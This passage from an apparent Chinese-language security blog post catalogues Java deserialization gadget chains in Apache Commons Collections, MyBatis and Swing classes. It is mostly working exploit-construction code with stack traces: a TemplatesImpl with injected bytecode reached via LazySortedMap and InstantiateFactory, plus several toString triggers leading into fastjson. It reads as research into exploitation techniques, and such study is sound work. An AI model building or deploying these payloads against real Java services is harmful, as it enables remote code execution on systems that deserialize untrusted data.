<span class="hljs-type">boolean</span> <span class="hljs-title function_">equals</span><span class="hljs-params">(Object obj)</span> &#123;<br>        <span class="hljs-keyword">if</span> (obj == <span class="hljs-built_in">this</span>) &#123;<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br>        &#125;<br>        <span class="hljs-keyword">if</span> (obj <span class="hljs-keyword">instanceof</span> Map == <span class="hljs-literal">false</span>) &#123;<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>        &#125;<br>        <span class="hljs-type">Map</span> <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> (Map) obj;<br>        <span class="hljs-keyword">if</span> (map.size() != size()) &#123;<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>        &#125;<br>        <span class="hljs-type">MapIterator</span> <span class="hljs-variable">it</span> <span class="hljs-operator">=</span> mapIterator();<br>        <span class="hljs-keyword">try</span> &#123;<br>            <span class="hljs-keyword">while</span> (it.hasNext()) &#123;<br>                <span class="hljs-type">Object</span> <span class="hljs-variable">key</span> <span class="hljs-operator">=</span> it.next();<br>                <span class="hljs-type">Object</span> <span class="hljs-variable">value</span> <span class="hljs-operator">=</span> it.getValue();<br>                <span class="hljs-keyword">if</span> (value == <span class="hljs-literal">null</span>) &#123;<br>                    <span class="hljs-keyword">if</span> (map.get(key) != <span class="hljs-literal">null</span> || map.containsKey(key) == <span class="hljs-literal">false</span>) &#123;<br>                        <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>                    &#125;<br>                &#125; <span class="hljs-keyword">else</span> &#123;<br>                    <span class="hljs-keyword">if</span> (value.equals(map.get(key)) == <span class="hljs-literal">false</span>) &#123;<br>                        <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>                    &#125;<br>                &#125;<br>            &#125;<br>        &#125; <span class="hljs-keyword">catch</span> (ClassCastException ignored)   &#123;<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>        &#125; <span class="hljs-keyword">catch</span> (NullPointerException ignored) &#123;<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>        &#125;<br>        <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br>    &#125;<br>  <br></code></pre></td></tr></table></figure>
+
+<p>有什么用，可控他们的hash值，然后触发equals，找子类没有equal（或者符合要求的equals），触发时调用抽象类的equals，完成调用<strong>Object1.equals.Object2</strong>。也就是走到xstring.equals(obj), obj.tostring. 做触发头。或者走map.get(key) 触发get方法。例若，treemap的get触发compare或者compareto，</p>
+<p>lazymap&#x2F;LazySortedMap&#x2F;DefaultedMap来触发transform.transform链子调用。</p>
+<ul>
+<li>列子。 太多了，随便构造</li>
+</ul>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><code class="hljs java">       <span class="hljs-type">TemplatesImpl</span> <span class="hljs-variable">templates</span> <span class="hljs-operator">=</span> TemplatesImpl.class.newInstance();<br>       setFieldValue(templates, <span class="hljs-string">&quot;_bytecodes&quot;</span>, targetByteCodes);<br>       setFieldValue(templates, <span class="hljs-string">&quot;_name&quot;</span>, <span class="hljs-string">&quot;name&quot;</span>);<br>       setFieldValue(templates, <span class="hljs-string">&quot;_class&quot;</span>, <span class="hljs-literal">null</span>);<br>		<span class="hljs-comment">//把map的hacode 搞成一致触发hashcode</span><br>			<span class="hljs-type">Map</span> <span class="hljs-variable">decorate</span> <span class="hljs-operator">=</span> LazySortedMap.decorate(<span class="hljs-keyword">new</span> <span class="hljs-title class_">ConcurrentSkipListMap</span>(), <span class="hljs-keyword">new</span> <span class="hljs-title class_">ConstantFactory</span>(<span class="hljs-number">1</span>));<br>       decorate.put(<span class="hljs-string">&quot;zZ&quot;</span>, <span class="hljs-number">2</span>); <br>		<span class="hljs-type">InstantiateFactory</span> <span class="hljs-variable">factory</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">InstantiateFactory</span>(TrAXFilter.class, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[]&#123;Templates.class&#125;, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]&#123;templates&#125;);<br>       <span class="hljs-type">FactoryTransformer</span> <span class="hljs-variable">transformer</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FactoryTransformer</span>(factory);<br><br>       utils.setFieldValue(decorate,<span class="hljs-string">&quot;factory&quot;</span>,transformer);<br><br>			<span class="hljs-comment">//把map的hacode 搞成一致触发hashcode</span><br>       <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>       hashMap.put(<span class="hljs-string">&quot;yy&quot;</span>, <span class="hljs-number">2</span>);<br>       <span class="hljs-type">HashedMap</span> <span class="hljs-variable">hashedMap</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashedMap</span>(hashMap);<br>			<span class="hljs-comment">//反序列化触发AbstractHashedMap的equals-》map.get-》LazySortedMap.get(没有找父类)-&gt;LazyMap.get-&gt;FactoryTransformer.transform-&gt;InstantiateFactory.create-&gt;newInstance</span><br>       <span class="hljs-type">byte</span>[] <span class="hljs-variable">serialize</span> <span class="hljs-operator">=</span> utils.serialize(utils.makeMap(decorate, hashedMap));<br>       utils.unserialize(serialize);<br><br>at org.apache.commons.collections.functors.InstantiateFactory.create(InstantiateFactory.java:<span class="hljs-number">149</span>)<br>at org.apache.commons.collections.functors.FactoryTransformer.transform(FactoryTransformer.java:<span class="hljs-number">73</span>)<br>at org.apache.commons.collections.map.LazyMap.get(LazyMap.java:<span class="hljs-number">158</span>)<br>at org.apache.commons.collections.map.AbstractHashedMap.equals(AbstractHashedMap.java:<span class="hljs-number">1272</span>)<br>at java.util.HashMap.putVal(HashMap.java:<span class="hljs-number">634</span>)<br>at java.util.HashMap.readObject(HashMap.java:<span class="hljs-number">1397</span>)<br>at sun.reflect.NativeMethodAccessorImpl.invoke0(Native Method)<br>at sun.reflect.NativeMethodAccessorImpl.invoke(NativeMethodAccessorImpl.java:<span class="hljs-number">62</span>)<br>at sun.reflect.DelegatingMethodAccessorImpl.invoke(DelegatingMethodAccessorImpl.java:<span class="hljs-number">43</span>)<br>at java.lang.reflect.Method.invoke(Method.java:<span class="hljs-number">497</span>)<br></code></pre></td></tr></table></figure>
+
+<p>再来整理下 可用的tostring</p>
+<h3 id="0x07-StringValueTransformer-cc-3-2-2-4-4可用"><a href="#0x07-StringValueTransformer-cc-3-2-2-4-4可用" class="headerlink" title="0x07 StringValueTransformer (cc) 3.2.2&#x2F;4.4可用"></a>0x07 StringValueTransformer (cc) 3.2.2&#x2F;4.4可用</h3><p>org.apache.commons.collections4.functors.StringValueTransformer#transform</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">transform</span><span class="hljs-params">(<span class="hljs-keyword">final</span> T input)</span> &#123;<br>    <span class="hljs-keyword">return</span> String.valueOf(input);<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>它会把传入的对象进行tostring</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><code class="hljs java">     <span class="hljs-comment">//cc4.4构造</span><br>			<span class="hljs-type">Transformer</span> <span class="hljs-variable">instance</span> <span class="hljs-operator">=</span> StringValueTransformer.stringValueTransformer();<br>       <span class="hljs-type">TransformingComparator</span> <span class="hljs-variable">Tcomparator</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">TransformingComparator</span>(instance);<br>       <span class="hljs-type">PriorityQueue</span> <span class="hljs-variable">queue</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">PriorityQueue</span>(<span class="hljs-number">1</span>);<br><br>       utils.setFieldValue(queue, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">2</span>);<br>       utils.setFieldValue(queue, <span class="hljs-string">&quot;comparator&quot;</span>, Tcomparator);<br>       utils.setFieldValue(queue, <span class="hljs-string">&quot;queue&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]&#123;tostringobj,<span class="hljs-number">1</span>&#125;);<br><br>at com.alibaba.fastjson.JSON.toString(JSON.java:<span class="hljs-number">857</span>)<br>at java.lang.String.valueOf(String.java:<span class="hljs-number">2994</span>)<br>at org.apache.commons.collections4.functors.StringValueTransformer.transform(StringValueTransformer.java:<span class="hljs-number">64</span>)<br>at org.apache.commons.collections4.functors.StringValueTransformer.transform(StringValueTransformer.java:<span class="hljs-number">29</span>)<br>at org.apache.commons.collections4.comparators.TransformingComparator.compare(TransformingComparator.java:<span class="hljs-number">84</span>)<br>at java.util.PriorityQueue.siftDownUsingComparator(PriorityQueue.java:<span class="hljs-number">721</span>)<br>at java.util.PriorityQueue.siftDown(PriorityQueue.java:<span class="hljs-number">687</span>)<br>at java.util.PriorityQueue.heapify(PriorityQueue.java:<span class="hljs-number">736</span>)<br>at java.util.PriorityQueue.readObject(PriorityQueue.java:<span class="hljs-number">795</span>)<br></code></pre></td></tr></table></figure>
+
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><code class="hljs java">	<span class="hljs-comment">//3.2.2 构造</span><br>       <span class="hljs-type">Transformer</span> <span class="hljs-variable">instance</span> <span class="hljs-operator">=</span> StringValueTransformer.getInstance();<br>       <span class="hljs-type">Map</span> <span class="hljs-variable">decorate</span> <span class="hljs-operator">=</span> LazyMap.decorate(<span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>(), instance);<br>       <span class="hljs-type">HashMap</span> <span class="hljs-variable">s</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>       <span class="hljs-type">TiedMapEntry</span> <span class="hljs-variable">tiedMapEntry</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">TiedMapEntry</span>(decorate,jsonObject);<br>       utils.setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>       Class&lt;?&gt; nodeE;<br>       nodeE = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Node&quot;</span>);<br>       <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">nodeEons</span> <span class="hljs-operator">=</span> nodeE.getDeclaredConstructor(<span class="hljs-type">int</span>.class, Object.class, Object.class, nodeE);<br>       nodeEons.setAccessible(<span class="hljs-literal">true</span>);<br>       <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeE, <span class="hljs-number">1</span>);<br>       Array.set(tbl, <span class="hljs-number">0</span>, nodeEons.newInstance(<span class="hljs-number">0</span>, tiedMapEntry, <span class="hljs-string">&quot;key1&quot;</span>, <span class="hljs-literal">null</span>));<br>       utils.setFieldValue(s, <span class="hljs-string">&quot;table&quot;</span>, tbl);<br><br>at com.alibaba.fastjson.JSON.toString(JSON.java:<span class="hljs-number">857</span>)<br>at java.lang.String.valueOf(String.java:<span class="hljs-number">2994</span>)<br>at org.apache.commons.collections.functors.StringValueTransformer.transform(StringValueTransformer.java:<span class="hljs-number">64</span>)<br>at org.apache.commons.collections.map.LazyMap.get(LazyMap.java:<span class="hljs-number">158</span>)<br>at org.apache.commons.collections.keyvalue.TiedMapEntry.getValue(TiedMapEntry.java:<span class="hljs-number">74</span>)<br>at org.apache.commons.collections.keyvalue.TiedMapEntry.hashCode(TiedMapEntry.java:<span class="hljs-number">121</span>)<br>at java.util.HashMap.hash(HashMap.java:<span class="hljs-number">338</span>)<br>at java.util.HashMap.readObject(HashMap.java:<span class="hljs-number">1397</span>)<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x08-StrictMap-MyBatis"><a href="#0x08-StrictMap-MyBatis" class="headerlink" title="0x08 StrictMap (MyBatis)"></a>0x08 StrictMap (MyBatis)</h3><p>org.apache.ibatis.session.Configuration.StrictMap#get</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs java"> <span class="hljs-keyword">protected</span> <span class="hljs-keyword">static</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">StrictMap</span>&lt;V&gt; <span class="hljs-keyword">extends</span> <span class="hljs-title class_">HashMap</span>&lt;String, V&gt; &#123;<br>     <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-keyword">final</span> <span class="hljs-type">long</span> <span class="hljs-variable">serialVersionUID</span> <span class="hljs-operator">=</span> -<span class="hljs-number">4950446264854982944L</span>;<br>     <span class="hljs-keyword">private</span> <span class="hljs-keyword">final</span> String name;<br>     <span class="hljs-keyword">private</span> BiFunction&lt;V, V, String&gt; conflictMessageProducer;        <br><span class="hljs-keyword">public</span> <span class="hljs-type">V</span> <span class="hljs-title function_">get</span><span class="hljs-params">(Object key)</span> &#123;<br>         <span class="hljs-type">V</span> <span class="hljs-variable">value</span> <span class="hljs-operator">=</span> <span class="hljs-built_in">super</span>.get(key);<br>         <span class="hljs-keyword">if</span> (value == <span class="hljs-literal">null</span>) &#123;<br>             <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-built_in">this</span>.name + <span class="hljs-string">&quot; does not contain value for &quot;</span> + key);<br>         &#125; <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (value <span class="hljs-keyword">instanceof</span> Ambiguity) &#123;<br>             <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(((Ambiguity)value).getSubject() + <span class="hljs-string">&quot; is ambiguous in &quot;</span> + <span class="hljs-built_in">this</span>.name + <span class="hljs-string">&quot; (try using the full name including the namespace, or rename one of the entries)&quot;</span>);<br>         &#125; <span class="hljs-keyword">else</span> &#123;<br>             <span class="hljs-keyword">return</span> value;<br>         &#125;<br>     &#125;<br></code></pre></td></tr></table></figure>
+
+<p>在进行get时要是这个key对应的vaule时null是，报错。key为对象直接和string拼接，会自动触发tostring。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><code class="hljs java">       <span class="hljs-type">Map</span> <span class="hljs-variable">s</span> <span class="hljs-operator">=</span> (Map) utils.createWithoutConstructor(<span class="hljs-string">&quot;org.apache.ibatis.session.Configuration$StrictMap&quot;</span>);<br>       utils.setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>       Class&lt;?&gt; nodeE;<br>       <span class="hljs-keyword">try</span> &#123;<br>           nodeE = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Node&quot;</span>);<br>       &#125; <span class="hljs-keyword">catch</span> (ClassNotFoundException e) &#123;<br>           nodeE = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Entry&quot;</span>);<br>       &#125;<br>       <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">nodeEons</span> <span class="hljs-operator">=</span> nodeE.getDeclaredConstructor(<span class="hljs-type">int</span>.class, Object.class, Object.class, nodeE);<br>       nodeEons.setAccessible(<span class="hljs-literal">true</span>);<br>       <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeE, <span class="hljs-number">1</span>);<br>       Array.set(tbl, <span class="hljs-number">0</span>, nodeEons.newInstance(<span class="hljs-number">0</span>,objtosting, <span class="hljs-literal">null</span>, <span class="hljs-literal">null</span>));<br>       utils.setFieldValue(s, <span class="hljs-string">&quot;table&quot;</span>, tbl);<br>       utils.setFieldValue(s, <span class="hljs-string">&quot;loadFactor&quot;</span>, <span class="hljs-number">1</span>);<br>       <span class="hljs-type">Map</span> <span class="hljs-variable">s2</span> <span class="hljs-operator">=</span> (Map) utils.createWithoutConstructor(<span class="hljs-string">&quot;org.apache.ibatis.session.Configuration$StrictMap&quot;</span>);<br>       utils.setFieldValue(s2, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>       utils.setFieldValue(s2, <span class="hljs-string">&quot;table&quot;</span>, tbl);<br>       utils.setFieldValue(s2, <span class="hljs-string">&quot;loadFactor&quot;</span>, <span class="hljs-number">1</span>);<br>       <span class="hljs-type">HashMap</span>&lt;Object, Object&gt; <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> utils.makeMap(s, s2);<br><br>at com.alibaba.fastjson.JSON.toString(JSON.java:<span class="hljs-number">857</span>)<br>at java.lang.String.valueOf(String.java:<span class="hljs-number">2994</span>)<br>at java.lang.StringBuilder.append(StringBuilder.java:<span class="hljs-number">131</span>)<br>at org.apache.ibatis.session.Configuration$StrictMap.get(Configuration.java:<span class="hljs-number">1062</span>)<br>at java.util.AbstractMap.equals(AbstractMap.java:<span class="hljs-number">469</span>)<br>at java.util.HashMap.putVal(HashMap.java:<span class="hljs-number">634</span>)<br>at java.util.HashMap.readObject(HashMap.java:<span class="hljs-number">1397</span>)<br>at sun.reflect.NativeMethodAccessorImpl.invoke0(Native Method)<br>at sun.reflect.NativeMethodAccessorImpl.invoke(NativeMethodAccessorImpl.java:<span class="hljs-number">62</span>)<br>at sun.reflect.DelegatingMethodAccessorImpl.invoke(DelegatingMethodAccessorImpl.java:<span class="hljs-number">43</span>)<br>at java.lang.reflect.Method.invoke(Method.java:<span class="hljs-number">497</span>)<br></code></pre></td></tr></table></figure>
+
+<p>org.apache.ibatis.binding.MapperMethod.ParamMap#get</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">V</span> <span class="hljs-title function_">get</span><span class="hljs-params">(Object key)</span> &#123;<br>    <span class="hljs-keyword">if</span> (!<span class="hljs-built_in">super</span>.containsKey(key)) &#123;<br>        <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">BindingException</span>(<span class="hljs-string">&quot;Parameter &#x27;&quot;</span> + key + <span class="hljs-string">&quot;&#x27; not found. Available parameters are &quot;</span> + <span class="hljs-built_in">this</span>.keySet());<br>    &#125; <span class="hljs-keyword">else</span> &#123;<br>        <span class="hljs-keyword">return</span> <span class="hljs-built_in">super</span>.get(key);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>不回构造，感觉是可以的</p>
+<h3 id="0x09-EventListenerList-UndoManager"><a href="#0x09-EventListenerList-UndoManager" class="headerlink" title="0x09 EventListenerList&#x2F;UndoManager"></a>0x09 EventListenerList&#x2F;UndoManager</h3><p>javax.swing.event.EventListenerList</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">protected</span> <span class="hljs-keyword">transient</span> <span class="hljs-type">Object</span>[] <span class="hljs-variable">listenerList</span> <span class="hljs-operator">=</span> NULL_ARRAY;    <br><span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">writeObject</span><span class="hljs-params">(ObjectOutputStream s)</span> <span class="hljs-keyword">throws</span> IOException &#123;<br>       <span class="hljs-type">Object</span>[] <span class="hljs-variable">lList</span> <span class="hljs-operator">=</span> listenerList;<br>       s.defaultWriteObject();<br><br>       <span class="hljs-comment">// Save the non-null event listeners:</span><br>       <span class="hljs-keyword">for</span> (<span class="hljs-type">int</span> <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>; i &lt; lList.length; i+=<span class="hljs-number">2</span>) &#123;<br>           <span class="hljs-type">Class</span>&lt;?&gt; <span class="hljs-variable">t</span> <span class="hljs-operator">=</span> (Class)lList[i];<br>           <span class="hljs-type">EventListener</span> <span class="hljs-variable">l</span> <span class="hljs-operator">=</span> (EventListener)lList[i+<span class="hljs-number">1</span>];<br>           <span class="hljs-keyword">if</span> ((l!=<span class="hljs-literal">null</span>) &amp;&amp; (l <span class="hljs-keyword">instanceof</span> Serializable)) &#123;<br>               s.writeObject(t.getName());<br>               s.writeObject(l);<br>           &#125;<br>       &#125;<br><br>       s.writeObject(<span class="hljs-literal">null</span>);<br>   &#125;<br><br>   <span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">readObject</span><span class="hljs-params">(ObjectInputStream s)</span><br>       <span class="hljs-keyword">throws</span> IOException, ClassNotFoundException &#123;<br>       listenerList = NULL_ARRAY;<br>       s.defaultReadObject();<br>       Object listenerTypeOrNull;<br><br>       <span class="hljs-keyword">while</span> (<span class="hljs-literal">null</span> != (listenerTypeOrNull = s.readObject())) &#123;<br>           <span class="hljs-type">ClassLoader</span> <span class="hljs-variable">cl</span> <span class="hljs-operator">=</span> Thread.currentThread().getContextClassLoader();<br>           <span class="hljs-type">EventListener</span> <span class="hljs-variable">l</span> <span class="hljs-operator">=</span> (EventListener)s.readObject();<br>           <span class="hljs-type">String</span> <span class="hljs-variable">name</span> <span class="hljs-operator">=</span> (String) listenerTypeOrNull;<br>           ReflectUtil.checkPackageAccess(name);<br>           add((Class&lt;EventListener&gt;)Class.forName(name, <span class="hljs-literal">true</span>, cl), l);<br>       &#125;<br>   &#125;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">synchronized</span> &lt;T <span class="hljs-keyword">extends</span> <span class="hljs-title class_">EventListener</span>&gt; <span class="hljs-type">void</span> <span class="hljs-title function_">add</span><span class="hljs-params">(Class&lt;T&gt; t, T l)</span> &#123;<br>       <span class="hljs-keyword">if</span> (l==<span class="hljs-literal">null</span>) &#123;<br>           <span class="hljs-comment">// In an ideal world, we would do an assertion here</span><br>           <span class="hljs-comment">// to help developers know they are probably doing</span><br>           <span class="hljs-comment">// something wrong</span><br>           <span class="hljs-keyword">return</span>;<br>       &#125;<br>       <span class="hljs-keyword">if</span> (!t.isInstance(l)) &#123;<br>           <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;Listener &quot;</span> + l +<br>                                        <span class="hljs-string">&quot; is not of type &quot;</span> + t);<br>         <br>         .....<br></code></pre></td></tr></table></figure>
+
+<p>lList要属于EventListener。反序列化触发add，add中不属于class时lList拼接字符触发tostirng。listenerList是一个 Object[]可控，满足。刚好UndoManager满足属于EventListener，它的toString最后会触发任意类的tostring。</p>
+<p>javax.swing.undo.UndoManager#toString</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">toString</span><span class="hljs-params">()</span> &#123;<br>    <span class="hljs-keyword">return</span> <span class="hljs-built_in">super</span>.toString() + <span class="hljs-string">&quot; limit: &quot;</span> + limit +<br>        <span class="hljs-string">&quot; indexOfNextAdd: &quot;</span> + indexOfNextAdd;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>触发父类toString</p>
+<p>javax.swing.undo.CompoundEdit#toString</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">toString</span><span class="hljs-params">()</span><br>&#123;<br>    <span class="hljs-keyword">return</span> <span class="hljs-built_in">super</span>.toString()<br>        + <span class="hljs-string">&quot; inProgress: &quot;</span> + inProgress<br>        + <span class="hljs-string">&quot; edits: &quot;</span> + edits;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>edits属性可控完成字符拼接，触发tstring。</p>
+<p>构造</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">EventListenerList</span> <span class="hljs-title function_">eventtostring</span><span class="hljs-params">(Object o)</span> <span class="hljs-keyword">throws</span> Exception&#123;<br>    <span class="hljs-type">EventListenerList</span> <span class="hljs-variable">list</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">EventListenerList</span>();<br>    <span class="hljs-type">UndoManager</span> <span class="hljs-variable">manager</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">UndoManager</span>();<br>    <span class="hljs-type">Vector</span> <span class="hljs-variable">vector</span> <span class="hljs-operator">=</span> (Vector) getFieldValue(manager, <span class="hljs-string">&quot;edits&quot;</span>);<br>    vector.add(o);<br>    setFieldValue(list, <span class="hljs-string">&quot;listenerList&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[] &#123; Map.class, manager &#125;);<br>    <span class="hljs-keyword">return</span> list;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x10-TextAndMnemonicHashMap"><a href="#0x10-TextAndMnemonicHashMap" class="headerlink" title="0x10 TextAndMnemonicHashMap"></a>0x10 TextAndMnemonicHashMap</h3><p>java.util.AbstractMap#equals</p>
